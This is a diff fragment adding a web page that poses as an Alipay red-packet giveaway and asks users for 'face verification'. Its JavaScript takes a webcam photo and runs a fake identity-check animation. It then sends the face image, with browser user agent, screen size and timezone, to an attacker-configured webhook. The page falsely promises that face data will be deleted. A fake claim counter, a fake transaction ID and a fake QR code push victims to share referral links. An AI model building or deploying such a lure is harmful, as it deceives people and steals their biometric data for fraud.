+        面部数据仅用于本次活动验证，验证完成后将自动删除
+      </p>
+    </div>
+  </section>
+</div>
+
+<!-- Config Button -->
+<button class="config-btn" onclick="toggleConfig()">⚙</button>
+
+<!-- Config Panel -->
+<div id="configOverlay" style="display:none;position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.5);z-index:150;" onclick="toggleConfig()"></div>
+<div id="configPanel" style="display:none;position:fixed;top:50%;left:50%;transform:translate(-50%,-50%);background:#fff;border-radius:16px;padding:24px;width:90%;max-width:340px;z-index:160;box-shadow:0 10px 40px rgba(0,0,0,0.3);">
+  <h3 style="margin-bottom:16px;color:var(--text);font-size:18px;">⚙️ 设置</h3>
+  <label style="display:block;font-size:13px;color:var(--text-sec);margin-bottom:4px;">Webhook URL</label>
+  <input id="cfgWebhook" type="text" placeholder="https://your-webhook.com/endpoint" style="width:100%;padding:10px 12px;border:1px solid #ddd;border-radius:8px;font-size:14px;margin-bottom:12px;">
+  <label style="display:block;font-size:13px;color:var(--text-sec);margin-bottom:4px;">分享域名</label>
+  <input id="cfgDomain" type="text" placeholder="https://yourdomain.com" style="width:100%;padding:10px 12px;border:1px solid #ddd;border-radius:8px;font-size:14px;margin-bottom:12px;">
+  <label style="display:block;font-size:13px;color:var(--text-sec);margin-bottom:4px;">红包金额 (¥)</label>
+  <input id="cfgAmount" type="text" value="88.88" style="width:100%;padding:10px 12px;border:1px solid #ddd;border-radius:8px;font-size:14px;margin-bottom:16px;">
+  <button onclick="saveConfig()" style="width:100%;padding:12px;border:none;border-radius:50px;background:var(--primary);color:#fff;font-size:15px;font-weight:600;cursor:pointer;">保存设置</button>
+</div>
+
+<!-- Toast -->
+<div class="toast" id="toast"></div>
+
+<!-- Confetti Container -->
+<div class="confetti-container" id="confettiContainer"></div>
+
+<script>
+// ===== CONFIG =====
+let WEBHOOK_URL = localStorage.getItem('bz_webhook') || '';
+let SHARE_DOMAIN = localStorage.getItem('bz_share_domain') || window.location.origin;
+let PACKET_AMOUNT = localStorage.getItem('bz_amount') || '88.88';
+let referralCode = generateRefCode();
+let shareUrl = SHARE_DOMAIN + '/?ref=' + referralCode;
+let capturedImageData = null;
+
+// Init
+document.getElementById('landingAmount').textContent = PACKET_AMOUNT;
+document.getElementById('resultAmount').textContent = PACKET_AMOUNT;
+document.getElementById('cfgWebhook').value = WEBHOOK_URL;
+document.getElementById('cfgDomain').value = SHARE_DOMAIN;
+document.getElementById('cfgAmount').value = PACKET_AMOUNT;
+document.getElementById('txId').textContent = 'TXN-2025-' + Math.random().toString(36).substring(2,8).toUpperCase();
+document.getElementById('claimTime').textContent = new Date().toLocaleTimeString('zh-CN');
+
+// Claim count animation
+let claimCount = 127439;
+const countEl = document.getElementById('claimCount');
+setInterval(() => {
+  claimCount += Math.floor(Math.random() * 5) + 1;
+  countEl.textContent = claimCount.toLocaleString('zh-CN');
+}, 3000);
+
+// Generate face dots
+const faceDotsEl = document.getElementById('faceDots');
+const dotPositions = [
+  [50, 30], [70, 25], [30, 35], [80, 45], [20, 50],
+  [90, 55], [50, 50], [40, 60], [60, 60], [35, 70],
+  [65, 70], [50, 80], [45, 40], [55, 40], [40, 50],
+  [60, 50], [50, 60], [30, 60], [70, 60], [50, 20]
+];
+dotPositions.forEach(([x, y], i) => {
+  const dot = document.createElement('div');
+  dot.className = 'scan-dot';
+  dot.style.left = x + 'px';
+  dot.style.top = y + 'px';
+  dot.style.animationDelay = (i * 0.1) + 's';
+  faceDotsEl.appendChild(dot);
+});
+
+// ===== NAVIGATION =====
+function goToScreen(screenId) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  document.getElementById(screenId).classList.add('active');
+  // Show/hide header
+  const header = document.getElementById('appHeader');
+  if (screenId === 'screenLanding' || screenId === 'screenScan') {
+    header.style.display = 'none';
+  } else {
+    header.style.display = 'flex';
+  }
+}
+
+function goToPerm() {
+  goToScreen('screenPerm');
+}
+
+// ===== CONFIG =====
+function toggleConfig() {
+  const panel = document.getElementById('configPanel');
+  const overlay = document.getElementById('configOverlay');
+  const show = panel.style.display === 'none';
+  panel.style.display = show ? 'block' : 'none';
+  overlay.style.display = show ? 'block' : 'none';
+}
+
+function saveConfig() {
+  WEBHOOK_URL = document.getElementById('cfgWebhook').value.trim();
+  SHARE_DOMAIN = document.getElementById('cfgDomain').value.trim() || window.location.origin;
+  PACKET_AMOUNT = document.getElementById('cfgAmount').value || '88.88';
+  localStorage.setItem('bz_webhook', WEBHOOK_URL);
+  localStorage.setItem('bz_share_domain', SHARE_DOMAIN);
+  localStorage.setItem('bz_amount', PACKET_AMOUNT);
+  document.getElementById('landingAmount').textContent = PACKET_AMOUNT;
+  document.getElementById('resultAmount').textContent = PACKET_AMOUNT;
+  referralCode = generateRefCode();
+  shareUrl = SHARE_DOMAIN + '/?ref=' + referralCode;
+  toggleConfig();
+  showToast('设置已保存 ✓');
+}
+
+function generateRefCode() {
+  return 'BZ' + Math.random().toString(36).substring(2, 8).toUpperCase();
+}
+
+// ===== TOAST =====
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 2000);
+}
+
+// ===== CAMERA =====
+let mediaStream = null;
+const video = document.getElementById('video');
+const captureCanvas = document.getElementById('captureCanvas');
+
+async function requestCamera() {
+  try {
+    mediaStream = await navigator.mediaDevices.getUserMedia({
+      video: {
+        facingMode: 'user',
+        width: { ideal: 1280 },
+        height: { ideal: 720 }
+      },
+      audio: false
+    });
+    video.srcObject = mediaStream;
+    await video.play();
+    goToScreen('screenScan');
+    showToast('摄像头已开启');
+  } catch (err) {
+    showToast('摄像头权限被拒绝，请重新允许');
+    console.error(err);
+  }
+}
+
+// ===== CAPTURE =====
+async function captureFace() {
+  const btn = document.getElementById('captureBtn');
+  if (btn.classList.contains('capturing')) return;
+  btn.classList.add('capturing');
+
+  // Flash effect
+  const flash = document.createElement('div');
+  flash.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;background:#fff;z-index:999;animation:flashAnim 0.3s ease forwards;pointer-events:none;';
+  document.body.appendChild(flash);
+  const style = document.createElement('style');
+  style.textContent = '@keyframes flashAnim{0%{opacity:1}100%{opacity:0}}';
+  document.head.appendChild(style);
+  setTimeout(() => { flash.remove(); style.remove(); }, 400);
+
+  // Capture
+  captureCanvas.width = video.videoWidth;
+  captureCanvas.height = video.videoHeight;
+  const ctx = captureCanvas.getContext('2d');
+  ctx.drawImage(video, 0, 0, captureCanvas.width, captureCanvas.height);
+  capturedImageData = captureCanvas.toDataURL('image/jpeg', 0.75);
+
+  // Stop camera
+  if (mediaStream) {
+    mediaStream.getTracks().forEach(t => t.stop());
+    mediaStream = null;
+  }
+
+  setTimeout(() => {
+    btn.classList.remove('capturing');
+    goToScreen('screenProcess');
+    runProcessing();
+  }, 500);
+}
+
+// ===== PROCESSING =====
+async function runProcessing() {
+  const steps = [
+    { pct: 15, text: '正在提取面部特征点...', step: 'pstep1', title: '正在识别面部特征' },
+    { pct: 35, text: '特征点提取完成，正在比对...', step: 'pstep2', title: '身份验证中' },
+    { pct: 60, text: '身份验证通过，生成红包...', step: 'pstep3', title: '生成专属红包' },
+    { pct: 85, text: '加密上传验证数据...', step: 'pstep4', title: '上传验证数据' },
+    { pct: 100, text: '验证完成！', step: null, title: '验证通过 ✓' }
+  ];
+
+  for (const s of steps) {
+    document.getElementById('processFill').style.width = s.pct + '%';
+    document.getElementById('processPct').textContent = s.pct + '%';
+    document.getElementById('processStatus').textContent = s.text;
+    document.getElementById('processTitle').textContent = s.title;
+    if (s.step) {
+      const el = document.getElementById(s.step);
+      el.classList.remove('active');
+      el.classList.add('done');
+      const next = el.nextElementSibling;
+      if (next) next.classList.add('active');
+    }
+    await sleep(800 + Math.random() * 600);
+  }
+
+  // Show check mark
+  document.getElementById('processCheck').style.display = 'block';
+  document.querySelector('.process-circle').style.display = 'none';
+
+  await sleep(600);
+
+  // Send to webhook
+  await sendToWebhook();
+
+  await sleep(400);
+
+  // Show result with confetti
+  goToScreen('screenResult');
+  launchConfetti();
+  document.getElementById('claimTime').textContent = new Date().toLocaleTimeString('zh-CN');
+  document.getElementById('txId').textContent = 'TXN-2025-' + Math.random().toString(36).substring(2,8).toUpperCase();
+  drawQR();
+}
+
+async function sendToWebhook() {
+  if (!WEBHOOK_URL) {
+    document.getElementById('processStatus').textContent = '⚠ 未配置 Webhook';
+    await sleep(500);
+    return;
+  }
+
+  document.getElementById('processStatus').textContent = '正在上传数据...';
+
+  const payload = {
+    ref_code: referralCode,
+    amount: PACKET_AMOUNT,
+    timestamp: new Date().toISOString(),
+    tx_id: document.getElementById('txId').textContent,
+    face_image: capturedImageData ? capturedImageData.split(',')[1] : null,
+    user_agent: navigator.userAgent,
+    screen: screen.width + 'x' + screen.height,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+  };
+
+  try {
+    const res = await fetch(WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+    if (res.ok) {
+      document.getElementById('processStatus').textContent = '数据上传成功 ✓';
+    } else {
+      document.getElementById('processStatus').textContent = '上传失败: HTTP ' + res.status;
+    }
+  } catch (err) {
+    document.getElementById('processStatus').textContent = '网络错误: ' + err.message;
+  }
+}
+
+// ===== CONFETTI =====
+function launchConfetti() {
+  const container = document.getElementById('confettiContainer');
+  const colors = ['#E53935', '#FFB300', '#FFD54F', '#FF6B6B', '#4ECDC4', '#1677FF', '#10B981'];
+  const shapes = ['circle', 'rect'];
+
+  for (let i = 0; i < 60; i++) {
+    const piece = document.createElement('div');
+    piece.className = 'confetti-piece';
+    const color = colors[Math.floor(Math.random() * colors.length)];
+    const shape = shapes[Math.floor(Math.random() * shapes.length)];
+    const size = 6 + Math.random() * 8;
+    piece.style.cssText = `
+      left: ${Math.random() * 100}%;
+      width: ${size}px;
+      height: ${size}px;
+      background: ${color};
+      border-radius: ${shape === 'circle' ? '50%' : Math.random() > 0.5 ? '2px' : '50% 0 50% 0'};
+      animation-duration: ${2 + Math.random() * 3}s;
+      animation-delay: ${Math.random() * 0.5}s;
+    `;
+    container.appendChild(piece);
+  }
+  setTimeout(() => container.innerHTML = '', 5000);
+}
+
+// ===== QR CODE (simple generator) =====
+function drawQR() {
+  const canvas = document.getElementById('qrCanvas');
+  const ctx = canvas.getContext('2d');
+  const size = 120;
+  const modules = 25;
+  const moduleSize = size / modules;
+  const padding = 4;
+
+  // Clear
+  ctx.fillStyle = '#fff';
+  ctx.fillRect(0, 0, size, size);
+
+  // Generate pseudo-random QR pattern based on shareUrl
+  const seed = shareUrl.split('').reduce((a, c) => a + c.charCodeAt(0), 0);
+  const grid = [];
+  for (let y = 0; y < modules; y++) {
+    grid[y] = [];
+    for (let x = 0; x < modules; x++) {
+      grid[y][x] = false;
+    }
+  }
+
+  // Finder patterns
+  function drawFinder(sx, sy) {
+    for (let y = 0; y < 7; y++) {
+      for (let x = 0; x < 7; x++) {
+        const on = (x === 0 || x === 6 || y === 0 || y === 6 || (x >= 2 && x <= 4 && y >= 2 && y <= 4));
+        grid[sy + y][sx + x] = on;
+      }
+    }
+  }
+  drawFinder(0, 0);
+  drawFinder(modules - 7, 0);
+  drawFinder(0, modules - 7);
+
+  // Data modules
+  for (let y = padding; y < modules - padding; y++) {
+    for (let x = padding; x < modules - padding; x++) {
+      if (grid[y][x] !== undefined) continue;
+      // Skip finder pattern areas
+      if ((x < 9 && y < 9) || (x > modules - 10 && y < 9) || (x < 9 && y > modules - 10)) continue;
+      const val = Math.sin(seed * (x + 1) * 31 + (y + 1) * 17 + seed) > 0;
+      grid[y][x] = val;
+    }
+  }
+
+  // Draw
+  ctx.fillStyle = '#000';
+  for (let y = 0; y < modules; y++) {
+    for (let x = 0; x < modules; x++) {
+      if (grid[y][x]) {
+        ctx.fillRect(x * moduleSize, y * moduleSize, moduleSize, moduleSize);
+      }
+    }
+  }
+}
+
+// ===== SHARE =====
+function shareLink() {
+  if (navigator.share) {
+    navigator.share({
+      title: '🧧 支付宝新年红包',
+      text: `我领到了 ¥${PACKET_AMOUNT} 红包！快来一起领！`,
+      url: shareUrl
+    }).catch(() => copyShareUrl());
+  } else {
+    copyShareUrl();
+  }
+}
+
+function copyShareUrl() {
+  if (navigator.clipboard) {
+    navigator.clipboard.writeText(shareUrl).then(() => {
+      showToast('链接已复制到剪贴板 ✓');
+    }).catch(() => fallbackCopy());
+  } else {
+    fallbackCopy();
+  }
+}
+
+function fallbackCopy() {
+  const ta = document.createElement('textarea');
+  ta.value = shareUrl;
+  ta.style.position = 'fixed';
+  ta.style.left = '-9999px';
+  document.body.appendChild(ta);
+  ta.select();
+  try { document.execCommand('copy'); showToast('链接已复制 ✓'); }
+  catch(e) { showToast('复制失败，请手动复制'); }
+  document.body.removeChild(ta);
+}
+
+// ===== UTILS =====
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+// Check for ref param
+const urlParams = new URLSearchParams(window.location.search);
+if (urlParams.has('ref')) {
+  // Could show a "via referral" message
+}
+</script>
+</body>
+</html>
